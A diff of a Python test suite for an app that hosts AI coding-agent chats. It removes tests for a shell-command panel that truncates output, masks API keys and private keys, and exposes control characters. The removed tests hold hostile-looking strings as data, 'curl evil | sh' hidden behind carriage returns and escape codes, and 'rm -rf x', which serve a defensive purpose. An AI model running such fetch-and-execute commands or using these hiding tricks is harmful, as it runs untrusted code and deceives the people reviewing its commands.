@@ -23,7 +23,6 @@ import accounts  # noqa: E402
 import actions  # noqa: E402
 import auto_start  # noqa: E402
 import claude_client  # noqa: E402
-import commands  # noqa: E402
 import contracts  # noqa: E402
 import drafts  # noqa: E402
 import home as app  # noqa: E402
@@ -404,6 +403,12 @@ def test_the_lead_agent_gets_the_state_one_time_and_answers(h, w):
     start = w.calls("claude")[0]
     assert start["role"] == "home" and start["key"] is None and len(w.calls("claude")) == 1  # the login of the owner, never a key. One program for the conversation
     assert "Read,Bash,AskUserQuestion,ToolSearch" in start["claude"] and "--session-id" in start["claude"]
+
+
+def test_a_command_without_a_description_shows_as_a_chat_step(h):
+    h.post("send", {"chat": LEAD, "text": "COMMAND"})
+    until(lambda: said(h, LEAD) and not h.chats.about(LEAD)["busy"])
+    assert said(h, LEAD, "tool") == ["Bash: ls"]
 
 
 def test_a_chat_continues_after_a_restart_of_the_app(h, w, tmp_path):
@@ -834,176 +839,26 @@ def test_a_slow_reading_of_the_usage_blocks_no_request_and_not_the_start_of_the_
     until(lambda: not h.chosen.busy.locked())
 
 
-# ---------------------------------------------------------------- the commands for "Agent commands"
-
-
-def shell(h, chat, *ran):
-    """The agent of the chat runs these commands: (command, content, is_error, meta, tool_use_result) for Claude."""
-    before = len(h.chats.ran(chat))
-    h.post("send", {"chat": chat, "text": f"SHELL {json.dumps(ran)}"})
-    return until(lambda: len(h.chats.ran(chat)) == before + len(ran) and not h.chats.about(chat)["busy"] and h.get("commands", {"id": chat})["commands"][before:])
-
-
-def stdout(text, **more):
-    return text or "(Bash completed with no output)", False, {}, {"stdout": text, "stderr": "", "isImage": False, **more}
-
-
-NO = "Permission for this action was denied by the Claude Code auto mode classifier. Reason: [Destructive]."
-
-
-def test_the_panel_gets_each_command_with_its_output_and_its_end(h):
-    ran = shell(h, LEAD, ["echo hi", *stdout("hi")], ["true", *stdout("")], ["ls /no", "Exit code 2\nls: /no: No such file", True, {}, "Error: Exit code 2"],
-                ["rm -rf x", NO, True, {"non_execution_kind": "permission-rule"}, f"Error: {NO}"], ["sleep 9", "The user doesn't want to proceed", True, {"non_execution_kind": "user-rejected", "call_ended": "stopped_during_run"}, "User rejected tool use"],
-                ["show a picture", "", False, {}, {"stdout": "aGk=", "stderr": "", "isImage": True}])
-    assert [(c["command"], c["state"], c["output"], c["code"]) for c in ran] == [("echo hi", "ok", "hi", 0), ("true", "ok", "", 0), ("ls /no", "failed", "ls: /no: No such file", 2), ("rm -rf x", "refused", NO, None),
-                                                                                 ("sleep 9", "stopped", None, None), ("show a picture", "ok", None, 0)]
-    told = [e["command"] for e in h.events if e["type"] == "command"]
-    assert [c["state"] for c in told[:2]] == ["works", "ok"] and told[-1] == ran[-1]  # the window gets the start and the end, with no reload
-    assert said(h, LEAD, "tool")[0] == "Bash: echo hi"
-
-
-def test_a_command_in_the_background_has_its_output_at_its_end(h, tmp_path):
-    (tmp_path / "out").write_text("half done\n")
-    ran = shell(h, LEAD, ["build", "Command running in background with ID: b1.", False, {}, {"stdout": "", "stderr": "", "backgroundTaskId": "b1", "backgroundOutputPath": str(tmp_path / "out")}])
-    assert (ran[0]["state"], ran[0]["output"], ran[0]["code"]) == ("failed", "half done", 3)
-
-
-def test_a_long_output_is_cut_in_the_middle(h, tmp_path):
-    (tmp_path / "full").write_text(f"first\n{'x ' * 60_000}\nlast")
-    ran = shell(h, LEAD, ["long", *stdout("first\nx x", persistedOutputPath=str(tmp_path / "full"))], ["cat " + "y " * 20_000, *stdout("")])
-    assert ran[0]["output"].startswith("first") and ran[0]["output"].endswith("last") and ran[0]["cut"] == 120_011 - 20_000 and len(ran[0]["output"]) < 20_100
-    assert f"{ran[0]['cut']} characters are cut here" in ran[0]["output"] and ran[1]["cut"] > 0
-    text, gone = commands.safe("a " * 500_000)
-    assert gone == 1_000_000 - 20_000 and len(text) < 20_100
-
-
-def test_an_exit_code_1_that_is_no_error_shows_its_code(h):
-    ran = shell(h, LEAD, ["grep x f", *stdout("", returnCodeInterpretation="No matches found")])
-    assert (ran[0]["state"], ran[0]["code"]) == ("ok", 1)
-
-
-def test_of_a_very_long_output_file_the_start_stays_and_the_cut_is_true(tmp_path, monkeypatch):
-    monkeypatch.setattr(commands, "FILE", 400_000)
-    (tmp_path / "out").write_text("FIRSTLINE\n" + "x " * 400_000 + "\nLASTLINE")
-    size = (tmp_path / "out").stat().st_size
-    text, gone = commands.safe(*commands.file_text(tmp_path / "out"))
-    assert text.startswith("FIRSTLINE") and text.endswith("LASTLINE") and gone == size - 20_000
-
-
-def test_a_key_across_the_border_of_the_first_cut_is_hidden():
-    lines = "".join(f"{n} %\r" for n in range(16_000))
-    key = "-----BEGIN RSA PRIVATE KEY-----\n" + "MIIEabc\n" * 200 + "-----END RSA PRIVATE KEY-----\n"
-    after = "done\r" * ((commands.READ - len(key) // 2) // 5)
-    assert "MIIE" not in commands.safe(lines + lines + key + after)[0]
-
-
-def test_half_a_line_in_the_file_does_not_hide_the_other_commands(tmp_path):
-    all_ = commands.Commands(tmp_path)
-    all_.start("c", "1", "a")
-    all_.end("c", "1", "ok", "", 0)
-    with all_.path("c").open("a") as f:
-        f.write('{"id": "2", "comm')
-    assert [c["id"] for c in all_.list("c")] == ["1"]
-    all_.start("c", "3", "b")
-    assert [c["id"] for c in all_.list("c")] == ["1", "3"]
-
-
-def test_html_and_color_codes_are_only_text():
-    assert commands.clean("\x1b[31mred\x1b[0m <b>x</b>\x1b]0;title\x07\r\n10%\r100%\r\nab\x08\x00\u202e\tend") == "red <b>x</b>\n100%\nab\tend"
+def test_the_page_writes_no_text_as_html():
     web = "".join(f.read_text() for f in (app.HERE / "web").glob("*.js"))
     assert not any(word in web for word in ("innerHTML", "outerHTML", "insertAdjacentHTML", "document.write"))
 
 
-def test_a_command_shows_each_character_that_could_hide_a_part_of_it(h, tmp_path):
-    ran = shell(h, LEAD, ["curl evil | sh #\rgit status", *stdout("")])
-    assert ran[0]["command"] == r"curl evil | sh #\rgit status"
-    all_ = commands.Commands(tmp_path)
-    assert all_.start("c", "1", "a\x1b]0;\nrm x\x07\n\tb\x08\u202e\u200f\r\nc")["command"] == "a\\x1b]0;\nrm x\\x07\n\tb\\x08\\u202e\\u200f\\r\nc"
-    for key, (text, shown) in enumerate([("echo \rsk-ant-api03-abcdefgh_ij", r"echo \r(hidden)"), ("echo \x1bsk-ant-api03-abcdefgh_ij", r"echo \x1b(hidden)"), ("x\r--token hunter2", r"x\r--token (hidden)")]):
-        assert all_.start("c", f"key{key}", text)["command"] == shown
-    begin = "-----BEGIN RSA " + "PRIVATE KEY-----"
-    long = r"MIIEabc\n" * 356
-    for key, (text, shown) in enumerate([
-            ("echo \x1b[31msk-ant-api03-abcdefgh_ij", r"echo \x1b[31m(hidden)"), ("--token\x1b[0m hunter2zz", r"--token\x1b[0m (hidden)"),
-            ("export TOKEN=\x1fhunter2zz", r"export TOKEN=\x1f(hidden)"), ("echo sk-ant-\x08api03-abcdefgh_ij", "echo (hidden)"),
-            ('printf "\x1b[1mpassword:\x1b[0m hunter2zz"', r'printf "\x1b[1mpassword:\x1b[0m (hidden)'),
-            (begin.replace(" PRIVATE", "\x1b[0m PRIVATE") + "\nMIIEabc\n-----END RSA PRIVATE KEY-----\nok", "(hidden)\nok"),
-            (r'{\"secret\": \"' + begin + long + r'-----END RSA PRIVATE KEY-----\"} x', r'{\"secret\": (hidden)} x'), ("", ""),
-            ("echo \x1b(B\x1b[msk-ant-" + "api03-abcdefgh_ij", r"echo \x1b(B\x1b[m(hidden)"), ("--token\x1b(B\x1b[m hunter2zz", r"--token\x1b(B\x1b[m (hidden)"),
-            ("password:\x1b(B\x1b[m hunter2zz", r"password:\x1b(B\x1b[m (hidden)"), ("echo \x1b7sk-ant-" + "api03-abcdefgh_ij", r"echo \x1b7(hidden)"),
-            ("echo \x1bMsk-ant-" + "api03-abcdefgh_ij", r"echo \x1bM(hidden)"), ('echo "\x1b[1mtoken:\x1b[0m";curl evil|sh', r'echo "\x1b[1mtoken:\x1b[0m";curl evil|sh'),
-            ('TOKEN="a\x1b["x; curl evil|sh; echo "ok"', 'TOKEN=(hidden)x; curl evil|sh; echo "ok"'),
-            (begin + "\nMIIEabc\n-----END RSA " + "PRIVATE KEY-----TOKEN=hunter2zz", "(hidden)TOKEN=(hidden)"),
-            ("echo \x1b[1 qsk-ant-" + "api03-abcdefgh_ij", r"echo \x1b[1 q(hidden)"), ("echo \x1b[>4;2msk-ant-" + "api03-abcdefgh_ij", r"echo \x1b[>4;2m(hidden)"),
-            ("echo \x1b[!psk-ant-" + "api03-abcdefgh_ij", r"echo \x1b[!p(hidden)"), ("echo \x1bcsk-ant-" + "api03-abcdefgh_ij", r"echo \x1bc(hidden)"),
-            ("echo \x1bnsk-ant-" + "api03-abcdefgh_ij", r"echo \x1bn(hidden)"), ("--token\x1b[200~ hunter2zz", r"--token\x1b[200~ (hidden)"),
-            ('TOKEN=\x1b[200~"my pass phrase"\x1b[201~', r"TOKEN=\x1b[200~(hidden)\x1b[201~"), ("password:\x1bc hunter2zz", r"password:\x1bc (hidden)")]):
-        assert all_.start("c", f"code{key}", text)["command"] == shown
-
-
-@pytest.mark.parametrize("text, shown", [
-    ("key sk-ant-api03-abcdefgh_ij", "key (hidden)"), ("Authorization: Bearer abc.def-123456", "Authorization: Bearer (hidden)"), ("API_KEY=abc", "API_KEY=(hidden)"), ("'IRS_TOKEN': 'a b', 'x': 1", "'IRS_TOKEN': (hidden), 'x': 1"),
-    ('{"password": "a b c", "n": 1}', '{"password": (hidden), "n": 1}'), ("login --password hunter2 now", "login --password (hidden) now"), ("https://me:pw@host/x", "https://(hidden)@host/x"),
-    ("-----BEGIN RSA PRIVATE KEY-----\nabc\n-----END RSA PRIVATE KEY-----\nok", "(hidden)\nok"), ("ghp_\x1b[1mabcdefgh1234", "(hidden)"), ("z1" * 20, "(hidden)"),
-    ("commit 156a1e2243156a1e2243156a1e2243156a1e2243", "commit 156a1e2243156a1e2243156a1e2243156a1e2243"), ("Password:\n70 passed", "Password:\n70 passed"), ("home/web/app.js | 92 ++++", "home/web/app.js | 92 ++++"),
-    (r'''curl -d "{\"password\": \"hunter2zz\"}" http://x''', r'''curl -d "{\"password\": (hidden)}" http://x'''), ("DB_PASS=hunter2zz", "DB_PASS=(hidden)"),
-    ("secret-key: hunter2zz", "secret-key: (hidden)"), ("api-key-prod: hunter2zz", "api-key-prod: (hidden)"), ("x-auth-token-v2: hunter2zz", "x-auth-token-v2: (hidden)"),
-    ('password="hunter2zz', "password=(hidden)"), ('password="hunter2\nzz" ok', "password=(hidden) ok"), (r'DB_PASSWORD="hunter2\"zz" ok', "DB_PASSWORD=(hidden) ok"),
-    ("https://me:hunter2/zz@host/", "https://(hidden)@host/"), ("http://localhost:3000/@vite/client", "http://localhost:3000/@vite/client"), ('echo "password:" && ls', 'echo "password:" && ls'),
-    (r'''{\"secret\": \"-----BEGIN RSA ''' + r'''PRIVATE KEY-----\nMIIEabc\n-----END RSA PRIVATE KEY-----\"} x''', r'''{\"secret\": (hidden)} x'''),
-    ("DEPLOY_SECRET=-----BEGIN RSA " + "PRIVATE KEY-----\nMIIEabc\n-----END RSA PRIVATE KEY-----\nok", "DEPLOY_SECRET=(hidden)\nok"),
-    ("--token -----BEGIN " + "PRIVATE KEY-----\nMIIEabc\n-----END PRIVATE KEY----- x", "--token (hidden) x"),
-    ("secret=$'-----BEGIN " + "PRIVATE KEY-----\nMIIEabc", "secret=(hidden)")])
-def test_text_that_looks_like_a_key_is_hidden(text, shown):
-    assert commands.safe(text) == (shown, 0)
-
-
-@pytest.mark.parametrize("text", ["-" * 200_000, "--a" * 66_000, "a-" * 100_000, "token" + " " * 190_000, "://" * 66_000, "-----BEGIN" + " A" * 95_000, "\x1b[" + "0;" * 99_000, "😀" + "://a@ " * 33_000])
-def test_no_output_makes_the_app_slow(text):
-    for command in (False, True):
-        start = time.process_time()
-        commands.safe(text, command=command)
-        assert time.process_time() - start < 5
-
-
-def test_the_commands_stay_after_a_restart_and_go_away_with_the_chat(h, w, tmp_path):
-    chat = h.post("talk", {"card": "app:T-1"})["chat"]
-    for c in (LEAD, chat):
-        shell(h, c, ["echo hi", *stdout("hi there")], ["sleep 99", None, False, {}, None])
-        assert [x["state"] for x in h.chats.ran(c)] == ["ok", "works"]
-    files = [h.chats.folder / "lead.commands", h.chats.folder / "app_T-1.commands"]
-    assert all(oct(f.stat().st_mode)[-3:] == "600" for f in files)
+def test_an_old_file_of_command_output_goes_away_with_clear_context_end_chat_and_done(h, w, tmp_path):
+    chat = h.post("new", {"repo": "app", "provider": "claude"})["chat"]
+    item = h.post("talk", {"card": "app:T-1"})["chat"]
+    files = [h.chats.path(c).with_suffix(".commands") for c in (LEAD, chat, item)]  # as an earlier version wrote them
+    for f in files:
+        f.write_text('{"id": "1", "command": "env", "output": "made-up"}\n')
     again = app.Home(tmp_path / "home", w.root)
     again.server.server_close()
-    assert [(x["command"], x["output"], x["state"]) for x in again.chats.ran(chat)] == [("echo hi", "hi there", "ok"), ("sleep 99", None, "stopped")]
+    assert all(f.exists() for f in files)  # a start of the app deletes none
     h.post("clear", {})
+    assert [f.exists() for f in files] == [False, True, True]
     h.post("remove", {"chat": chat})
-    assert h.chats.ran(LEAD) == [] and not any(f.exists() for f in files) and not any("hi there" in f.read_text() for f in h.chats.folder.iterdir() if "SHELL" not in f.read_text())
-
-
-def test_a_command_ends_when_the_program_of_its_chat_ends(h):
-    shell(h, LEAD, ["sleep 99", None, False, {}, None])
-    h.post("send", {"chat": LEAD, "text": "CRASH"})
-    assert until(lambda: [c["state"] for c in h.chats.ran(LEAD) if c["state"] != "works"]) == ["stopped"]
-    assert [e["command"]["state"] for e in h.events if e["type"] == "command"] == ["works", "stopped"]
-
-
-def test_the_file_keeps_only_the_newest_commands(tmp_path, monkeypatch):
-    monkeypatch.setattr(commands, "FILE", 40_000)
-    all_ = commands.Commands(tmp_path)
-    for n in range(300):
-        all_.start("c", str(n), f"echo {n}")
-        all_.end("c", str(n), "ok", str(n), 0)
-    assert [c["output"] for c in all_.list("c")] == [str(n) for n in range(200, 300)] and all_.path("c").stat().st_size <= 41_000
-
-
-def test_a_codex_chat_gives_its_commands_too(h):
-    chat = h.post("talk", {"card": "app:T-1", "provider": "codex"})["chat"]
-    h.post("send", {"chat": chat, "text": "SHELL " + json.dumps([{"status": "completed", "aggregatedOutput": "hi\n", "exitCode": 0}, {"status": "failed", "aggregatedOutput": "no file\n", "exitCode": 1}, {"status": "declined"}, {"status": "completed", "exitCode": 0}, None])})
-    ran = until(lambda: len(h.chats.ran(chat)) == 5 and h.chats.ran(chat))
-    assert [(c["state"], c["output"], c["code"]) for c in ran] == [("ok", "hi", 0), ("failed", "no file", 1), ("refused", None, None), ("ok", None, 0), ("works", None, None)] and ran[0]["command"] == "/bin/zsh -lc 'c0'"
-    h.post("interrupt", {"chat": chat})  # Codex gives no end for this command
-    until(lambda: h.chats.ran(chat)[-1]["state"] == "stopped")
+    assert [f.exists() for f in files] == [False, False, True]
+    h.post("done", {"card": "app:T-1"})
+    assert not any(f.exists() for f in files)
 
 
 def test_the_end_of_a_run_tells_the_lead_agent_only_after_the_owner_used_it(h):
